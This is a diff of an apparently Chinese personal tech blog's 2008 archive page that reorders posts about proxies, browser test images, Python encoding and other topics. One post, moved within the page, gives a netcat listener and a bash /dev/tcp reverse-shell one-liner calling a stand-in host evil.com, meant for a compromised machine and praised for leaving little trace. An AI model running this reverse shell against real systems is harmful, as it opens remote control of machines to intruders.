@@ -54,25 +54,6 @@
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/544014"  rel="bookmark" >
-              <h2 class="card-title">让squid, privoxy, polipo, varnish见鬼去吧，我用3proxy！</h2>
-            </a>
-            <p class="card-text"><p>说说为啥子要选择<a href="http://3proxy.ru/">3proxy</a>。说到代理，Windows下第一反映就是CCProxy，当然Linux下就是著名的squid。但是squid其实是一种cache，用来单纯做代理似乎有点浪费，而且我们做代理并不需要很强大的cache功能，相反，很多时候我们希望禁用掉cache，所以我选择了3proxy，只有HTTP代理功能，小巧方便。</p>
-<p>同样的开源产品有TinyProxy，但是TinyProxy不支持父级socks代理，而且安全漏洞也比3proxy多。</p>
-<p>使用3Proxy一般是为了给intranet搭建上游代理为socks的HTTP代理网关。例如TOR或者SSH。</p>
-<p>官方网站：<a href="http://3proxy.ru/">http://3proxy.ru/</a><br />
-下载：<a href="http://3proxy.ru/download/">http://3proxy.ru/download/</a><br />
-配置文档：<a href="http://3proxy.ru/doc/html/man3/3proxy.cfg.3.html">http://3proxy.ru/doc/html/man3/3proxy.cfg.3.html</a></p></p>
-            <div class="card-subtext muted-text">
-              <p>Posted <time datetime="2008-04-27T00:00:00+08:00">2008-04-27</time></p>
-<p>archive</p>            </div>
-          </article>
-        </div>
-
-
-        <!-- new article -->
-        <div class="card blog-card">
-          <article class="card-body">
             <a href="/archives/627396"  rel="bookmark" >
               <h2 class="card-title">【转贴】HP大中华区总裁孙振耀退休十五天后九大感言</h2>
             </a>
@@ -211,23 +192,15 @@ Carly Fiorina曾经对我说过“这个世界上有好想法的人很多，但�
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/626948"  rel="bookmark" >
-              <h2 class="card-title">bash下超小反弹式后门</h2>
+            <a href="/archives/627372"  rel="bookmark" >
+              <h2 class="card-title">好久不blogging了，改行twitter了</h2>
             </a>
-            <p class="card-text"><p>今天GNUCITIZEN上有一篇非常handy的文章 <a href="http://www.gnucitizen.org/blog/reverse-shell-with-bash/">Reverse Shell with Bash</a></p>
-<p>在自己电脑上<br />
-<code>nc -l -p 8080 -vvv</code></p>
-<p>然后在肉鸡上<br />
-<code>$ exec 5&lt;&gt;/dev/tcp/evil.com/8080
-$ cat &lt;&amp;5 | while read line; do $line 2&gt;&amp;5 &gt;&amp;5; done</code></p>
-<p>就得到反弹式shell了。</p>
-<p>实验了一下，不成功。<a href="http://www.linuxsir.org/main/doc/abs/abs3.7cnhtm/devproc.html#FTN.AEN14624">搜索</a>了下，原来编译bash的时候需要加一个 <code>--enable-net-redirections</code> 选项才能使用 /dev/tcp/ 这个特性。nnd。</p>
-<p>这种方法的特点是：不需要任何第三方工具，在肉鸡上留下非常少量的脚板印</p>
-<p>有空看一下可否通过binary hack来搞定这个选项。</p>
-<p>另外GNUCITIZEN的配图都好酷啊，比如这篇文章的<a href="http://flickr.com/photos/asolomon16/403446322/">配图</a>：<br />
-<img alt="freebsd shells" src="http://static.flickr.com/128/403446322_27502dffa2.jpg" /></p></p>
+            <p class="card-text"><p>发现很多时候blogging都是一句话说完，长篇大论的越来越少了，也确实懒得blogging了。</p>
+<p>基本都在twitter上吹水了。。。。。。</p>
+<p>当年blog那么多category，基本都很少update了。</p>
+<p>看来需要当年才开始玩电脑的激情啊～～</p></p>
             <div class="card-subtext muted-text">
-              <p>Posted <time datetime="2008-04-20T00:00:00+08:00">2008-04-20</time></p>
+              <p>Posted <time datetime="2008-04-27T00:00:00+08:00">2008-04-27</time></p>
 <p>archive</p>            </div>
           </article>
         </div>
@@ -304,6 +277,31 @@ Bad guys, good guys and sort of okay guys... what's your style?</p>
 <p><a href="http://silverbackapp.com/">http://silverbackapp.com/</a> 同理</p>
 <p>非常有意思的技术。真是把div的layer特性用得淋漓尽致啊。</p>
 <p>教程：<a href="http://www.thinkvitamin.com/features/design/how-to-recreate-silverbacks-parallax">http://www.thinkvitamin.com/features/design/how-to-recreate-silverbacks-parallax</a></p></p>
+            <div class="card-subtext muted-text">
+              <p>Posted <time datetime="2008-04-20T00:00:00+08:00">2008-04-20</time></p>
+<p>archive</p>            </div>
+          </article>
+        </div>
+
+
+        <!-- new article -->
+        <div class="card blog-card">
+          <article class="card-body">
+            <a href="/archives/626948"  rel="bookmark" >
+              <h2 class="card-title">bash下超小反弹式后门</h2>
+            </a>
+            <p class="card-text"><p>今天GNUCITIZEN上有一篇非常handy的文章 <a href="http://www.gnucitizen.org/blog/reverse-shell-with-bash/">Reverse Shell with Bash</a></p>
+<p>在自己电脑上<br />
+<code>nc -l -p 8080 -vvv</code></p>
+<p>然后在肉鸡上<br />
+<code>$ exec 5&lt;&gt;/dev/tcp/evil.com/8080
+$ cat &lt;&amp;5 | while read line; do $line 2&gt;&amp;5 &gt;&amp;5; done</code></p>
+<p>就得到反弹式shell了。</p>
+<p>实验了一下，不成功。<a href="http://www.linuxsir.org/main/doc/abs/abs3.7cnhtm/devproc.html#FTN.AEN14624">搜索</a>了下，原来编译bash的时候需要加一个 <code>--enable-net-redirections</code> 选项才能使用 /dev/tcp/ 这个特性。nnd。</p>
+<p>这种方法的特点是：不需要任何第三方工具，在肉鸡上留下非常少量的脚板印</p>
+<p>有空看一下可否通过binary hack来搞定这个选项。</p>
+<p>另外GNUCITIZEN的配图都好酷啊，比如这篇文章的<a href="http://flickr.com/photos/asolomon16/403446322/">配图</a>：<br />
+<img alt="freebsd shells" src="http://static.flickr.com/128/403446322_27502dffa2.jpg" /></p></p>
             <div class="card-subtext muted-text">
               <p>Posted <time datetime="2008-04-20T00:00:00+08:00">2008-04-20</time></p>
 <p>archive</p>            </div>
@@ -750,16 +748,12 @@ things are done now, I guess I'd better learn how to do it."</p>
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/625808"  rel="bookmark" >
-              <h2 class="card-title">[python]解决xmpp.simplexml出现xml.parsers.expat.ExpatError: not well-formed</h2>
+            <a href="/archives/625802"  rel="bookmark" >
+              <h2 class="card-title">Say ¥€$ to OOXML</h2>
             </a>
-            <p class="card-text"><p>编码问题一直是非纯Unicode编程语言的痛！</p>
-<p>做一个小东西的时候用到了 xmpppy，有一句代码是：<br />
-<code>oob = xmpp.simplexml.XML2Node( u'&lt;x xmlns="jabber ![:x](http://static.blogcn.com/wp-includes/images/smilies/icon_mad.gif) ![:o](http://static.blogcn.com/wp-includes/images/smilies/icon_surprised.gif) ob"&gt;&lt;url&gt;http://labs.dormforce.net/services/&lt;/url&gt;&lt;desc&gt;测试&lt;/desc&gt;&lt;/x&gt;' )</code></p>
-<p>调试的时候老是出现 'ascii' codec can't encode characters in position 65-66: ordinal not in range(12 <img alt="8)" src="http://static.blogcn.com/wp-includes/images/smilies/icon_cool.gif" /></p>
-<p>调试了很久发现xmpp的库源码没有使用utf-8，打开 <code>_python_lib_path_ /xmpp/simplexml.py</code> ，在开头添加一句<code>#coding:utf-8</code></p>
-<p>问题解决。</p>
-<p>一般来说，彻底搞定Python的编码有3个地方要检查：1. 控制台编码 2. 文件保存编码 3. 文件编码标志</p></p>
+            <p class="card-text"><p><img alt="M$ ooxml" src="http://news.mydrivers.com/img/20080227/S10281336.jpg" /></p>
+<p>微软用钱开路，把OOXML弄成了ISO标准，¥€$！！！</p>
+<p>ps HTML里的转义字符 &yen; &#165;表示的 Janpanese yen, U+00A5 ISOnum，那么¥和￥有啥子区别呢？</p></p>
             <div class="card-subtext muted-text">
               <p>Posted <time datetime="2008-03-31T00:00:00+08:00">2008-03-31</time></p>
 <p>archive</p>            </div>
@@ -770,12 +764,22 @@ things are done now, I guess I'd better learn how to do it."</p>
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/625802"  rel="bookmark" >
-              <h2 class="card-title">Say ¥€$ to OOXML</h2>
+            <a href="/archives/625810"  rel="bookmark" >
+              <h2 class="card-title">微软官方XP/Vista IE6/7/8 VirtualPC 镜像下载</h2>
             </a>
-            <p class="card-text"><p><img alt="M$ ooxml" src="http://news.mydrivers.com/img/20080227/S10281336.jpg" /></p>
-<p>微软用钱开路，把OOXML弄成了ISO标准，¥€$！！！</p>
-<p>ps HTML里的转义字符 &yen; &#165;表示的 Janpanese yen, U+00A5 ISOnum，那么¥和￥有啥子区别呢？</p></p>
+            <p class="card-text"><p>写网站的要测试IE6, 7, 8等不同浏览器的效果，微软就出了个VirtualPC的镜像～～2008-7-3过期～～</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE6_VPC.EXE">IE6_VPC.EXE</a><br />
+435.1 MB</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7_VPC.EXE">IE7_VPC.EXE</a><br />
+434.3 MB</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS1.exe">IE7-VIS1.exe</a><br />
+700.0 MB</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS2.rar">IE7-VIS2.rar</a><br />
+700.0 MB</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS3.rar">IE7-VIS3.rar</a><br />
+590.5 MB</p>
+<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE8_VPC.EXE">IE8_VPC.EXE</a><br />
+438.6 MB</p></p>
             <div class="card-subtext muted-text">
               <p>Posted <time datetime="2008-03-31T00:00:00+08:00">2008-03-31</time></p>
 <p>archive</p>            </div>
@@ -804,22 +808,16 @@ things are done now, I guess I'd better learn how to do it."</p>
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/625810"  rel="bookmark" >
-              <h2 class="card-title">微软官方XP/Vista IE6/7/8 VirtualPC 镜像下载</h2>
+            <a href="/archives/625808"  rel="bookmark" >
+              <h2 class="card-title">[python]解决xmpp.simplexml出现xml.parsers.expat.ExpatError: not well-formed</h2>
             </a>
-            <p class="card-text"><p>写网站的要测试IE6, 7, 8等不同浏览器的效果，微软就出了个VirtualPC的镜像～～2008-7-3过期～～</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE6_VPC.EXE">IE6_VPC.EXE</a><br />
-435.1 MB</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7_VPC.EXE">IE7_VPC.EXE</a><br />
-434.3 MB</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS1.exe">IE7-VIS1.exe</a><br />
-700.0 MB</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS2.rar">IE7-VIS2.rar</a><br />
-700.0 MB</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE7-VIS3.rar">IE7-VIS3.rar</a><br />
-590.5 MB</p>
-<p><a href="http://download.microsoft.com/download/b/7/2/b72085ae-0f04-4c6f-9182-bf1ee90f5273/IE8_VPC.EXE">IE8_VPC.EXE</a><br />
-438.6 MB</p></p>
+            <p class="card-text"><p>编码问题一直是非纯Unicode编程语言的痛！</p>
+<p>做一个小东西的时候用到了 xmpppy，有一句代码是：<br />
+<code>oob = xmpp.simplexml.XML2Node( u'&lt;x xmlns="jabber ![:x](http://static.blogcn.com/wp-includes/images/smilies/icon_mad.gif) ![:o](http://static.blogcn.com/wp-includes/images/smilies/icon_surprised.gif) ob"&gt;&lt;url&gt;http://labs.dormforce.net/services/&lt;/url&gt;&lt;desc&gt;测试&lt;/desc&gt;&lt;/x&gt;' )</code></p>
+<p>调试的时候老是出现 'ascii' codec can't encode characters in position 65-66: ordinal not in range(12 <img alt="8)" src="http://static.blogcn.com/wp-includes/images/smilies/icon_cool.gif" /></p>
+<p>调试了很久发现xmpp的库源码没有使用utf-8，打开 <code>_python_lib_path_ /xmpp/simplexml.py</code> ，在开头添加一句<code>#coding:utf-8</code></p>
+<p>问题解决。</p>
+<p>一般来说，彻底搞定Python的编码有3个地方要检查：1. 控制台编码 2. 文件保存编码 3. 文件编码标志</p></p>
             <div class="card-subtext muted-text">
               <p>Posted <time datetime="2008-03-31T00:00:00+08:00">2008-03-31</time></p>
 <p>archive</p>            </div>
@@ -1733,22 +1731,6 @@ qeRiUv8BAA8ABr33PxcSHh7kWxmQga8naQsy<br />
         <!-- new article -->
         <div class="card blog-card">
           <article class="card-body">
-            <a href="/archives/624401"  rel="bookmark" >
-              <h2 class="card-title">【有图有真相】《The Bourne Identity 谍影重重》 里的人民币</h2>
-            </a>
-            <p class="card-text"><p><img alt="13.JPG" src="http://image-001.yo2cdn.com/wp-content/uploads/74/7487/2008/02/13.JPG" /></p>
-<p><img alt="2.JPG" src="http://image-001.yo2cdn.com/wp-content/uploads/74/7487/2008/02/2.JPG" /></p>
-<p>由于遭受未知来源的ARP攻击全校断网了几个小时，于是看电影打发时间。结果很火星的在《<a href="http://www.douban.com/subject/1304102/">谍影重重</a>》发现了人民币，看来外国特务潜入我国比较频繁啊。大概在主角Bourne进银行拿到了自己的箱子，打开一堆钞票的时候，哇～～～</p></p>
-            <div class="card-subtext muted-text">
-              <p>Posted <time datetime="2008-02-29T00:00:00+08:00">2008-02-29</time></p>
-<p>archive</p>            </div>
-          </article>
-        </div>
-
-
-        <!-- new article -->
-        <div class="card blog-card">
-          <article class="card-body">
             <a href="/archives/624402"  rel="bookmark" >
               <h2 class="card-title">[IE]去掉“此页包含安全和非安全项目”提示</h2>
             </a>
@@ -1763,6 +1745,22 @@ qeRiUv8BAA8ABr33PxcSHh7kWxmQga8naQsy<br />
 <p>顺便发现微软一个很搞笑的<a href="http://support.microsoft.com/kb/184960/en-us">KB184960</a>，它说这个提示是：<br />
 This behavior is by design. You cannot disable this error message.</p>
 <p>最后吼一句：有没有谁知道一种系统tweak软件，能够根据调节的动作自动生成reg/bat/vbs/inf文件？并且支持通过WMI和远程注册表来调节？</p></p>
+            <div class="card-subtext muted-text">
+              <p>Posted <time datetime="2008-02-29T00:00:00+08:00">2008-02-29</time></p>
+<p>archive</p>            </div>
+          </article>
+        </div>
+
+
+        <!-- new article -->
+        <div class="card blog-card">
+          <article class="card-body">
+            <a href="/archives/624401"  rel="bookmark" >
+              <h2 class="card-title">【有图有真相】《The Bourne Identity 谍影重重》 里的人民币</h2>
+            </a>
+            <p class="card-text"><p><img alt="13.JPG" src="http://image-001.yo2cdn.com/wp-content/uploads/74/7487/2008/02/13.JPG" /></p>
+<p><img alt="2.JPG" src="http://image-001.yo2cdn.com/wp-content/uploads/74/7487/2008/02/2.JPG" /></p>
+<p>由于遭受未知来源的ARP攻击全校断网了几个小时，于是看电影打发时间。结果很火星的在《<a href="http://www.douban.com/subject/1304102/">谍影重重</a>》发现了人民币，看来外国特务潜入我国比较频繁啊。大概在主角Bourne进银行拿到了自己的箱子，打开一堆钞票的时候，哇～～～</p></p>
             <div class="card-subtext muted-text">
               <p>Posted <time datetime="2008-02-29T00:00:00+08:00">2008-02-29</time></p>
 <p>archive</p>            </div>
